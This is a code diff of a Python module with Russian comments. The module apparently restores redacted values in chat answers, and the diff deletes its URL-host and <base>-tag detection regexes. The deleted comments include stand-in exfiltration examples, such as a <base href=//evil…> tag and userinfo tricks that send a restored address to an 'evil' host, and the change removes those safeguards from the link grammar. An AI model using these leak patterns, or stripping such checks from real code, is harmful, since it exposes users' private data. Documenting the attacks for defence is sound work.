@@ -113,25 +113,6 @@ _LINK = re.compile(
     rf"|(?P<url>{_START}\S*{_END})",
     re.IGNORECASE,
 )
-# Каждый адрес внутри ссылки и его хост — по правилам браузера: косые за началом адреса пропускаются, имя
-# пользователя с паролем не содержит «/?#\» и кончается на последнем «@» («a@наш:1@evil…» ведёт на evil),
-# хост кончается на «/», «\», «:», «?» или «#». Пробелы имя пользователя не кончают: браузер кодирует их как
-# «%20», и «https://наш x@evil…» в атрибуте ведёт на evil. У «file:///путь» хоста нет — это локальный файл (а
-# «file:////узел/…» — путь UNC, его хост находится как обычно); у «file://C:/…» и «file:\\C:\…» тоже: буква диска
-# с «:» или «|» перед косой — начало пути, а не хост (WHATWG URL, file host state). Имя пользователя не тянется через
-# начало адреса с особой схемой («//a:https:@…»): у того адреса свой хост, и поиск остаётся линейным на
-# «https:https:…»; любое другое начало адреса содержит «/» или «\», на которых имя пользователя тоже кончается. Хост в
-# квадратных скобках (IPv6) кончается и на «/», «\», «?», «#», как у браузера: незакрытая «[» иначе читалась бы до конца
-# цели с каждого «//» («//a@[x//a@[x…» — квадратичное время). Перед «:» хост бывает и пустым — нашим он не бывает: в записи
-# «https://:8080<EMAIL_1>evil…» адреса нет, а после восстановления «@» из оригинала делает «:8080…» именем пользователя, а
-# хостом — то, что за «@». Пустой хост перед «/», «?» и «#» браузер отвергает, и такой адрес никуда не ведёт.
-_URL_HOSTS = re.compile(
-    r"file:[/\\]{2}(?:[/\\](?![/\\])|[a-z][:|](?![^/\\?#]))"
-    rf"|(?:(?:{_AUTHORITY})[/\\]*+(?:(?:(?!{_SPECIAL})[^/?#\\])*@)?|(?=www\.))"
-    r"(\[[^\]/\\?#\s]+\](?=[/\\:?#\s]|\Z)|[^/\\:?#\s]+|(?=:))",
-    re.IGNORECASE,
-)
-_MAILTO_SCHEME = re.compile(r"(?<![\w+.-])mailto:", re.IGNORECASE)
 
 # Ссылка без схемы и без «www.», которую делает markdown-it с linkify (linkify-it 5, fuzzyLink включён по умолчанию; это
 # markdown-it 14 — предпросмотр VS Code и чаты на нём; linkify-it 6 и markdown-it 15 его выключили): имя с точкой, последняя
@@ -231,11 +212,6 @@ class _Restorer:
         return rust.known_host(self, host, guard, FIXED_RANK, _grammar())
 
 
-# Тег <base> меняет узел всех адресов без узла на странице: «<base href=//evil…><img src=p?q=<EMAIL_1>>»
-# грузит с evil. Какой у него адрес, не важно: базу можно задать и ссылками на знаки, и после других тегов.
-_BASE = re.compile(r"<\s*base[\s/>]", re.IGNORECASE)
-
-
 def restore(state: ChatState, answer: str, settings: Settings, *, raw_marks: bool = False) -> RestoreResult:
     """Подставляет оригиналы вместо замен чата. Замены сопоставляются только точно."""
     return _restore(_Restorer(state, settings), answer, raw_marks=raw_marks)
@@ -256,8 +232,7 @@ def _restore(restorer: _Restorer, answer: str, *, streaming: bool = False, raw_m
 def _grammar():
     # Общие с потоком выражения содержат обратные ссылки и проверки контекста.
     return SimpleNamespace(
-        link=_LINK, hosts=_URL_HOSTS, mailto=_MAILTO_SCHEME, nested=_NESTED_HTML,
-        address=_ADDRESS, start=re.compile(_START, re.I), arguments=_outside_tags,
+        link=_LINK, nested=_NESTED_HTML, address=_ADDRESS, arguments=_outside_tags,
         bare=rust.BareLinks(_FUZZY_LETTER, _FUZZY_TLD.pattern), suffix=hostmap.has_known_suffix,
         readers=rust.LinkReaders(_ENTITIES, [html.unescape(f"&#{n};") for n in range(160)]), limit=RestoreLimit,
     )
